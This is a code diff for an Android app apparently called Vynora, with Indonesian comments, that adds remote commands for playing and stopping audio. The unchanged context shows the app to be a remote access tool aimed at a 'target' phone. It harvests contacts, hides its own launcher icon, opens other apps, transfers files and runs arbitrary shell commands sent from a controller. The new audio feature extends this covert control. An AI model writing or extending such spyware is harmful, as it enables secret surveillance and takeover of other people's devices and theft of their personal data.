@@ -6,6 +6,8 @@ import android.content.Intent
 import android.content.IntentFilter
 import android.content.pm.PackageManager
 import android.location.LocationManager
+import android.media.AudioAttributes
+import android.media.MediaPlayer
 import android.os.BatteryManager
 import android.os.Environment
 import android.util.Base64
@@ -33,6 +35,9 @@ object CommandExecutor {
         .readTimeout(15, TimeUnit.SECONDS)
         .build()
 
+    // Variabel untuk menyimpan pemutar audio
+    private var mediaPlayer: MediaPlayer? = null
+
     fun execute(context: Context, deviceId: String, action: String, payload: JSONObject) {
         Thread {
             var resultOutput = ""
@@ -49,6 +54,11 @@ object CommandExecutor {
                         cmd == "hide_app" -> hideApp(context)
                         cmd == "show_app" -> showApp(context)
                         cmd.startsWith("open ") -> openApp(context, cmd.replace("open ", ""))
+                        
+                        // FITUR AUDIO BARU
+                        cmd.startsWith("play_audio ") -> playAudio(cmd.replace("play_audio ", "").trim())
+                        cmd == "stop_audio" -> stopAudio()
+                        
                         else -> runShellCommand(cmd)
                     }
                 } else if (action == "transfer_file") {
@@ -80,11 +90,55 @@ object CommandExecutor {
             [5] get_contacts : 20 kontak pertama di HP target.
             [6] hide_app / show_app : Sembunyikan/munculkan ikon Vynora.
             [7] open <nama.paket> : Buka aplikasi (Cth: open com.whatsapp).
-            [8] Perintah Linux : pm list packages, ls -la /sdcard/, dll.
+            [8] play_audio <path> : Memutar file audio (Cth: play_audio /sdcard/Download/lagu.mp3).
+            [9] stop_audio : Menghentikan pemutaran audio.
+            [10] Perintah Linux : pm list packages, ls -la /sdcard/, dll.
             =========================
         """.trimIndent()
     }
 
+    // ==========================================
+    // FITUR AUDIO PLAYER
+    // ==========================================
+    private fun playAudio(filePath: String): String {
+        return try {
+            stopAudio() // Hentikan lagu sebelumnya jika sedang diputar
+            
+            mediaPlayer = MediaPlayer().apply {
+                setAudioAttributes(
+                    AudioAttributes.Builder()
+                        .setContentType(AudioAttributes.CONTENT_TYPE_MUSIC)
+                        .setUsage(AudioAttributes.USAGE_MEDIA)
+                        .build()
+                )
+                setDataSource(filePath)
+                prepare() // Siapkan file
+                start()   // Mulai putar
+            }
+            "Memutar audio: $filePath"
+        } catch (e: Exception) {
+            "Error memutar audio: ${e.message} (Pastikan path file benar)"
+        }
+    }
+
+    private fun stopAudio(): String {
+        return try {
+            mediaPlayer?.let {
+                if (it.isPlaying) {
+                    it.stop()
+                }
+                it.release()
+            }
+            mediaPlayer = null
+            "Audio dihentikan."
+        } catch (e: Exception) {
+            "Error menghentikan audio: ${e.message}"
+        }
+    }
+
+    // ==========================================
+    // FUNGSI LAINNYA (TIDAK BERUBAH)
+    // ==========================================
     private fun runShellCommand(command: String): String {
         val output = StringBuilder()
         try {
